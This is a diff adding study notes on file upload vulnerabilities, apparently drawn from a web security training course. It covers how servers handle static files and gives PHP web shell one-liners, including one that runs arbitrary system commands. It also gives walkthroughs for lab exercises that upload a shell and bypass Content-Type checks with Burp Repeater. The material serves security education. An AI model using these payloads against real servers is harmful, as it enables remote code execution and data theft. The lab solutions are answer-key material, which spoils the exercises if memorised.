@@ -45,19 +45,227 @@ Historically, websites consisted almost entirely of static files that would be s
 
 ## How do web servers handle requests for static files? - Continued
 
+The process for handling these static files is still largely the same. At some point, the server parses the path in the request to identify the file extension. It then uses this to determine the type of the file being requested, typically by comparing it to a list of preconfigured mappings between extenstions and MIME types. What happens next depends on the fle type and the server's configuration.
+
+- If this files type is non-executable, such as an image or a static HTML page, the server may just send the file's contents to the client in an HTTP response.
+- If the file type is executable, such as a PHP file, and the server is configured to execute files of this type, it will assign variables based on the headers and parameters in the HTTP request before running the script. The resulting output may then be sent to the client in an HTTP response.
+- If the file type is executable, but the server is not configured to execute files of this type, it will generally respond with an error. However, in some cases, the contents of the file may still be served to the clients as plain text. Suc misconfiguration can occasionally be exploited to leak source code and other sensitive information. You can see an example of this in our information disclosure learing materials.
+
+> Tip: The `Content-Type` response header may provide clues as to what kind of file the server thinks it has served. If this header hasn't been explicitly set by the application code, it normally contains the result of the file extension/MIME type mapping.
+
+Now that you're familiar with the key concepts, let's look at how you can potentially exploit these kinds of vulnerabilities.
+
 ## Exploiting unrestricted file uploads to deploy a web shell
+
+From a security perspective, the worst possible scenario is when a website allows you to upload server-side scripts, such as PHP, Java, or Python files, and is also configured to execute them as code. This makes it trivial to create your own web shell on the server.
+
+> Webshell: A web shell is a malicious script that enables an attacker to execute arbitrary commands on a remote web server simply by sending HTTP requests to the right endpoint.
+
+If you're able to successfully upload a web shell, you effectively have full control over the server. This means you can read and write arbitray files, exfiltrate sensitive data, even use the server to pivot attakcs against bot internal infrastructure and other servers outside the network. For example, the following PHP one-liner could be used to read arbitrary files from the server's filesystem:
+
+```php
+<?php echo file_get_contents('/path/to/target/file'); ?>
+```
+Once uploaded, sending a request for this malicious file will return target file's contents in the response.
+
+A more versatile web shell may look something like this:
+
+```php
+<?php echo system($_GET['command']); ?>
+```
+This script enables you to pass an arbitrary system command via a query parameter as follows:
+
+```
+GET /example/exploit.php?command=id HTTP/1.1
+```
 
 ### Lab: Remote code execution via web shell upload
 
+This lab contains a vulnerable image upload function. It doesn't perform any validation on the files users upload before storing them on the server's filesytem.
+
+<details>
+<summary>Lab details, screenshots & walkthrough 0.1</summary>
+
+To solve the lab, upload a basic PHP web shell and use it to exfiltrate the contents of the file `/home/carlos/secret`. Submit this secret using the button provided in the lab banner.
+
+You can log in to your own account using the following credentials:`wiener:peter`
+
+**Screenshots:**
+
+![Login — login as wiener](images/lab-0.1-remote-code-execution-via-web-shell-upload/01-login.png)
+
+![My Account — avatar upload form](images/lab-0.1-remote-code-execution-via-web-shell-upload/02-my-account.png)
+
+![Payload — create php file via nvim](images/lab-0.1-remote-code-execution-via-web-shell-upload/03-payload-nvim.png)
+
+![File picker — select payload php](images/lab-0.1-remote-code-execution-via-web-shell-upload/04-file-picker.png)
+
+![Avatar — upload success](images/lab-0.1-remote-code-execution-via-web-shell-upload/05-avatar-uploaded.png)
+
+![Message — file uploaded](images/lab-0.1-remote-code-execution-via-web-shell-upload/06-uploaded-message.png)
+
+![Burp — HTTP history](images/lab-0.1-remote-code-execution-via-web-shell-upload/07-burp-history.png)
+
+![Burp Repeater — GET /files/avatars/...php](images/lab-0.1-remote-code-execution-via-web-shell-upload/08-repeater-request.png)
+
+![My Account — view avatar](images/lab-0.1-remote-code-execution-via-web-shell-upload/09-my-account-view.png)
+
+![Burp — response (secret)](images/lab-0.1-remote-code-execution-via-web-shell-upload/10-burp-response.png)
+
+![Submit solution — Answer](images/lab-0.1-remote-code-execution-via-web-shell-upload/11-submit-solution.png)
+
+![Lab solved](images/lab-0.1-remote-code-execution-via-web-shell-upload/12-solved.png)
+
+##### Tutorial
+
+1. Login `wiener:peter`, open **My account**.
+2. Create payload `exploit.php` (via nvim):
+   ```php
+   <?php echo file_get_contents('/home/carlos/secret'); ?>
+   ```
+3. Upload via **Avatar** → select `exploit.php`.
+4. In Burp → **Repeater** → `GET /files/avatars/exploit.php` → response contains the secret.
+5. Copy the secret → **Submit solution** (Answer) → solved.
+
+##### Reference
+
+<details>
+<summary>1. How file upload vulnerabilities work! — Intigriti</summary>
+
+Platform: YouTube
+Video: https://www.youtube.com/watch?v=rPdn88pO7x0
+Purpose: 👩‍🎓👨‍🎓 Learn about File Upload vulnerabilities. In this video, we are going to learn about ways on how to exploit file upload vulnerabilities.  
+
+</details>
+
+</details>
+
 ## Exploiting flawed validation of file uploads
+
+In the wild, it's unlikely that you'll find a website that has no protection against file upload attacks like we saw in  the previous lab. But just because defenses are in place, that doesn't mean that they're robutst. You can sometimes still exploit flaws in these mechanisms to obtain a webshell for remote code execution.
 
 ### Flawed file type validation
 
+When submitting HTML forms, the browser typically sends the provided data in a `POST` request with the content type `application/x-www-form-urlencoded`. This is fine for sending simple text like your name or address. However, it isn't suitable for sending large amounts of binary data, such as an entire image file or a PDF document. In this case, the content type `multipart/form-data` is preferred.
+
+### Flawed file type validation - Continued
+
+Consider a form containing fields for uploading an image, providing a description of it, and entering your username. Submitting such a form might result in a request that looks something like this:
+
+```
+POST /images HTTP/1.1
+    Host: normal-website.com
+    Content-Length: 12345
+    Content-Type: multipart/form-data; boundary=---------------------------012345678901234567890123456
+
+    ---------------------------012345678901234567890123456
+    Content-Disposition: form-data; name="image"; filename="example.jpg"
+    Content-Type: image/jpeg
+
+    [...binary content of example.jpg...]
+
+    ---------------------------012345678901234567890123456
+    Content-Disposition: form-data; name="description"
+
+    This is an interesting description of my image.
+
+    ---------------------------012345678901234567890123456
+    Content-Disposition: form-data; name="username"
+
+    wiener
+    ---------------------------012345678901234567890123456--
+```
+As you can see, the message body is split into separate parts for each of the form's inputs. Each part contains a `Content-Disposition` header, which provides some basic information about the input field it relates to. These individual parts may also contain their own `Content-Type` header, which tells the server the MIME type of the data that was submitted using this input.
+
+### Flawed file type validation - Continued 1
+
+One way that websites may attempt to validate file uploads is to check that this input-specific `Content-Type` header matches an expected MIME type. If the server is only expecting image files, for example, it may only allow types like `image/jpeg` and `image/png`. Problems can arise when the value of this header is implicitly trusted by the server. If no futher validation is peformed to check whether the contents of the file actually match the supposed MIME type, this defense can be easily bypassed using tools like Burp Repeater.
+
 ### Lab: Web shell upload via Content-Type restriction bypass
+
+This lab contains a vulnerable image upload function. It attempts to prevent users from uploading unexpected file types, but relies on checking user-controlable input to verify this.
+
+<details>
+<summary>Lab details, screenshots & walkthrough 0.2</summary>
+
+To solve the lab, upload a basic PHP web shell and use it to exfiltrate the contents of the file `/home/carlos/secret`. Submit this secret using the button provided in the lab banner. You can log in to your own account using the following credentials:`wiener:peter`
+
+**Screenshots:**
+
+![Login — login as wiener](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/01-login.png)
+
+![My Account — avatar upload](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/02-my-account.png)
+
+![File picker — select exploit.php](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/03-file-picker.png)
+
+![My Account](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/04-my-account.png)
+
+![Upload rejected — application/x-php not allowed](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/05-upload-rejected.png)
+
+![Burp — HTTP history](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/06-burp-history.png)
+
+![Burp Repeater — upload request](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/07-repeater.png)
+
+![Burp Repeater — change Content-Type to image/jpeg](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/08-repeater-2.png)
+
+![Burp Repeater — GET /files/avatars/exploit.php](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/09-get-file.png)
+
+![Submit solution — Answer](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/10-submit.png)
+
+![Lab solved](images/lab-0.2-web-shell-upload-via-content-type-restriction-bypass/11-solved.png)
+
+##### Tutorial
+
+1. Login `wiener:peter`, open **My account**.
+2. Create `exploit.php`: `<?php echo file_get_contents('/home/carlos/secret'); ?>`.
+3. Upload via **Avatar** → rejected (`application/x-php not allowed`).
+4. In Burp **Repeater**, change `Content-Type: application/x-php` → `image/jpeg`.
+5. Resend → upload success → `GET /files/avatars/exploit.php` → secret.
+6. Submit secret → solved.
+
+##### Reference
+
+<details>
+<summary>2. Web Shell Upload via Content-Type Restriction Bypass — Intigriti</summary>
+
+Platform: YouTube
+Video: https://www.youtube.com/watch?v=QHhn0-ermck
+Purpose: 👩‍🎓👨‍🎓 Learn about File Upload vulnerabilities. This lab attempts to prevent users from uploading unexpected file types, but relies on checking user-controllable input to verify this. To solve the lab, we'll upload a basic PHP web shell and use it to exfiltrate the contents of a "secret" file.
+
+</details>
+
+</details>
 
 ## Preventing file execution in user-accessible directories
 
+While it's clearly better to prevent dangerous file types being uploaded in the first place, the second line of defense is to stop the server from executing any scripts that do slip through the net.
+
+As a precaution, servers generally only run scripts whose MIME type they have been explicitly configured to execute. Otherwise, they may just return some kind of error message or, in some cases, serve the contents of the file as plain text instead:
+
+```
+GET /static/exploit.php?command=id HTTP/1.1
+    Host: normal-website.com
+
+
+    HTTP/1.1 200 OK
+    Content-Type: text/plain
+    Content-Length: 39
+
+    <?php echo system($_GET['command']); ?>
+```
+## Preventing file execution in user-accessible directories- Continued
+
+This behaviour is potentially interesting in its own right, as it way to leak source code, but it nullifies any attempt to create a web shell.
+
+This kind of configuraton often differs between directories. A directory to which user-supplied files are uploaded will likely have much stricter controls than ofter locations on the filesystem that are assumed to be out of reach for end users. If you can find a way to upload a script to a different directory that's not supposed to contain user-supplied files, the server may execute your script after all.
+
+> Tip: Web servers often use the `filename` field in `multipart/form-data` requests to determine the name and location where the file should be saved.
+
+You should also note that though you may send all of your requests to the same domain name, this often points to a reverse proxy server of some kind, such as a load balancer. Your requests will often be handled by additional servers behind the scenes, which may also be configured differently.
+
 ### Lab: Web shell upload via path traversal
+
+
 
 ## Insufficient blacklisting of dangerous file types
 
